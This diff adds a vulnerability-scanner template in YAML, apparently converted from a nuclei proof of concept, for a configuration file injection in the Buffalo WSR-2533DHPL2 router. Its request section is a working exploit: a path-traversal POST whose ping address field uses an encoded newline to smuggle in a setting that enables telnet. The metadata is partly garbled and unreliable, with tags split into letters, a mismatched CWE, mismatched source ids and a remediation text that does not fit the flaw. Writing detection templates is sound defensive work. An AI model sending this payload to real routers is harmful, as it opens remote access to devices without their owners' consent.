@@ -1,0 +1,73 @@
+Id:
+VulnIde: 'vuln-Tss-13488'
+Name: 'Buffalo WSR-2533DHPL2 - Configuration File Injection'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/images/..%2fapply_abstract.cgi'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      action=start_ping&submit_button=ping.html&action_params=blink_time%3D5&ARC_ping_ipaddress=127.0.0.1%0A
+      ARC_SYS_TelnetdEnable=1&ARC_ping_status=0&TMP_Ping_Type=4
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_any
+    Content: |-
+      /Success.htm
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      302
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Buffalo WSR-2533DHPL2 - Configuration File Injection
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-26227），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：b,u,f,f,a,l,o,,
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-26227）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=126227
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Buffalo WSR-2533DHPL2 - Configuration File Injection
+    Description: |
+      【语料描述】Buffalo WSR-2533DHPL2 - Configuration File Injection
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-26227），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：b,u,f,f,a,l,o,,
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-26227）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Buffalo WSR-2533DHPL2 - Configuration File Injection
+    Description: |
+      [Corpus] Buffalo WSR-2533DHPL2 - Configuration File Injection (xsssql aid-26227). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: b,u,f,f,a,l,o,,.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
